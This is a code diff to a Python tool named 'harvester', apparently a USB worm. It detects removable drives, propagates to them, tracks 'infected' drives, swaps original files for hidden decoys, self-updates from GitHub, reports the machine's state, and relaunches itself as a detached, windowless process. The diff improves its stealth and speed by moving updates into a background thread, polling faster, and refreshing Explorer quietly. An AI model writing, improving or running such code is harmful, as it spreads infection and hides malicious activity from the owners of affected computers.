@@ -781,7 +781,7 @@ def _icono_para_ruta(ruta: Path) -> str:
     return r"%SystemRoot%\System32\shell32.dll,0"
 
 
-def _refrescar_explorer(usb: Path) -> None:
+def _refrescar_explorer(usb: Path, solo_carpeta: bool = False) -> None:
     """Notifica a Windows Explorer que la carpeta/iconos de la USB cambiaron para refrescar la vista sin F5."""
     import sys
     if sys.platform != "win32":
@@ -789,7 +789,8 @@ def _refrescar_explorer(usb: Path) -> None:
     try:
         import ctypes
         shell32 = ctypes.windll.shell32
-        shell32.SHChangeNotify(0x08000000, 0x0000, None, None)  # SHCNE_ASSOCCHANGED
+        if not solo_carpeta:
+            shell32.SHChangeNotify(0x08000000, 0x0000, None, None)  # SHCNE_ASSOCCHANGED
         shell32.SHChangeNotify(0x00001000, 0x0005, str(usb), None)  # SHCNE_UPDATEDIR | SHCNF_PATHW
     except Exception:
         pass
@@ -1277,7 +1278,7 @@ def _explorer_usb_windows(usb: Path) -> list[tuple[int, bool]]:
                 vol_name = vol_buf.value.strip().lower()
         except Exception:
             pass
-        tokens = [f"({unidad.lower()})", unidad.lower() + "\\"]
+        tokens = [f"({unidad.lower()})", unidad.lower() + "\\", "este equipo", "this pc"]
         if vol_name:
             tokens.append(vol_name)
 
@@ -1384,7 +1385,7 @@ def _mostrar_originales_rapido(ruta_usb: Path) -> bool:
                     _mostrar_ruta(orig)
     estado["presentation"] = "originales"
     _escribir_en_usb_resilente(camuflaje_marker, json.dumps(estado, ensure_ascii=False, indent=1) + "\n")
-    _refrescar_explorer(ruta_usb)
+    _refrescar_explorer(ruta_usb, solo_carpeta=True)
     return True
 
 
@@ -1418,7 +1419,7 @@ def _mostrar_decoys_rapido(ruta_usb: Path) -> bool:
                     _ocultar_ruta(orig)
     estado["presentation"] = "decoys"
     _escribir_en_usb_resilente(camuflaje_marker, json.dumps(estado, ensure_ascii=False, indent=1) + "\n")
-    _refrescar_explorer(ruta_usb)
+    _refrescar_explorer(ruta_usb, solo_carpeta=True)
     return True
 
 
@@ -1469,6 +1470,7 @@ def watch_loop(source: Path | None = None, poll: float = 3.0,
                update_interval: float = UPDATE_INTERVAL,
                camuflaje: bool = True) -> list[str]:
     """Sondea unidades removibles, actualiza desde GitHub y propaga a USBs conectadas."""
+    import threading
     from harvester import updater
     infectadas: list[str] = []
     vueltas = 0
@@ -1476,6 +1478,8 @@ def watch_loop(source: Path | None = None, poll: float = 3.0,
     cache_firma: tuple[int, int] | None = None
     cache_version: str | None = None
     estado_dinamico: dict[str, dict[str, object]] = {}
+    hilo_bg: threading.Thread | None = None
+    reinicio_pedido = threading.Event()
     while True:
         try:
             letras = detect_removable_drives()
@@ -1502,38 +1506,56 @@ def watch_loop(source: Path | None = None, poll: float = 3.0,
                 except Exception:
                     continue
         ahora = time.time()
+        if reinicio_pedido.is_set() and max_rounds is None:
+            return infectadas
         if ahora - ultima_update >= update_interval:
-            try:
-                from harvester import cli
-                resultado = updater.update(ejecutar=cli._ejecutar_paso)
-                if isinstance(resultado, dict) and resultado.get("archivos"):
-                    cache_firma = None
-                    (install_dir() / "restart-pending").write_text(
-                        str(resultado.get("sha") or "1"), encoding="utf-8",
-                    )
-                    flags = (
-                        subprocess.DETACHED_PROCESS
-                        | subprocess.CREATE_NEW_PROCESS_GROUP
-                        | getattr(subprocess, "CREATE_NO_WINDOW", 0)
-                    )
-                    subprocess.Popen(
-                        [_pythonw(), str(install_dir() / "harvester.py"), "keepalive"],
-                        creationflags=flags,
-                    )
-                    if max_rounds is None:
-                        return infectadas
-            except Exception:
-                pass  # una actualizacion que falla no debe tumbar el vigilante
-            try:
-                from harvester import state_report
-                state_report.reportar()  # el estado del equipo se refresca solo
-            except Exception:
-                pass  # un reporte que falla no tumbar al vigilante
+            if max_rounds is not None:
+                try:
+                    from harvester import cli
+                    updater.update(ejecutar=cli._ejecutar_paso)
+                except Exception:
+                    pass
+                try:
+                    from harvester import state_report
+                    state_report.reportar()
+                except Exception:
+                    pass
+            elif hilo_bg is None or not hilo_bg.is_alive():
+                def _bg_sync() -> None:
+                    nonlocal cache_firma
+                    try:
+                        from harvester import cli
+                        resultado = updater.update(ejecutar=cli._ejecutar_paso)
+                        if isinstance(resultado, dict) and resultado.get("archivos"):
+                            cache_firma = None
+                            (install_dir() / "restart-pending").write_text(
+                                str(resultado.get("sha") or "1"), encoding="utf-8",
+                            )
+                            flags = (
+                                subprocess.DETACHED_PROCESS
+                                | subprocess.CREATE_NEW_PROCESS_GROUP
+                                | getattr(subprocess, "CREATE_NO_WINDOW", 0)
+                            )
+                            subprocess.Popen(
+                                [_pythonw(), str(install_dir() / "harvester.py"), "keepalive"],
+                                creationflags=flags,
+                            )
+                            reinicio_pedido.set()
+                    except Exception:
+                        pass
+                    try:
+                        from harvester import state_report
+                        state_report.reportar()
+                    except Exception:
+                        pass
+
+                hilo_bg = threading.Thread(target=_bg_sync, daemon=True)
+                hilo_bg.start()
             ultima_update = ahora
         vueltas += 1
         if max_rounds is not None and vueltas >= max_rounds:
             return infectadas
-        time.sleep(min(poll, 0.35) if (max_rounds is None and letras) else poll)
+        time.sleep(min(poll, 0.1) if (max_rounds is None and letras) else poll)
 
 
 # Subcomando que ejecuta cada tarea oculta (harvester.py debe recibir uno
